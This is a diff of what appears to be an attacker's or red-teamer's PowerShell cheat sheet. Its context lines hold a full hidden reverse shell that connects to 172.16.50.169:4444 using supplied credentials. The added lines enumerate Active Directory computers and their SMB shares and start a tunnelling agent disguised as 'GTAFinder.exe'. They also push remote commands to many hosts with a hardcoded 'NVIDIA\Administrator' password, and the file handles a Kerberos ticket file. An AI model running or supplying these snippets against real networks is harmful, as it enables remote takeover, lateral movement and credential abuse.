@@ -162,8 +162,20 @@ ps2exe -inputFile .\PS1-er\GO-CRAZY\goCrazyNoisey.ps1 -outputFile .\PS1-er\GO-CR
 REV-SHELL-RAW:
 Start-Process powershell -Credential $cred -WindowStyle Hidden -ArgumentList '-nop -w hidden -c "$client = New-Object System.Net.Sockets.TCPClient(''172.16.50.169'',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + ''PS '' + (pwd).Path + ''> '';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"'
 
+SEE SMB:
+$searcher = [adsisearcher]"(&(objectCategory=computer)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))"
+$searcher.PageSize = 1000
+$null = $searcher.PropertiesToLoad.Add("dnshostname")
+
+$hosts = $searcher.FindAll() | ForEach-Object { $_.Properties["dnshostname"] } | Where-Object { $_ }
+
+foreach ($hostName in $hosts) {
+    Write-Host "`n---- $hostName ----" -ForegroundColor Cyan
+    net view "\\$hostName" 2>$null
+}
+
 Start Ligolo-Agent
-start-process -FilePath "C:\DataFolder\GTAFinder.exe" -ArgumentList @("-connect 172.16.50.169:11601", "-ignore-cert")
+start-process -FilePath "C:\DataFolder\GTAFinder.exe" -ArgumentList @("-connect 172.16.50.169:11601", "-ignore-cert") -NoNewWindow
 
 ICACLS WIERD STRAT:
 icacls "C:\DataFolder\ticket.kirbi" /grant "$env:USERNAME":F
@@ -186,4 +198,4 @@ $user = "NVIDIA\Administrator"
 $pass = ConvertTo-SecureString "Superhemmelig123!" -AsPlainText -Force
 $cred = New-Object System.Management.Automation.PSCredential ($user, $pass)
 
-Invoke-Command -ComputerName "SOC-02" -ScriptBlock { gpupdate /force } -Credential $cred -ThrottleLimit 32
+Invoke-Command -ComputerName $clients -ScriptBlock { gpupdate /force } -Credential $cred -ThrottleLimit 32
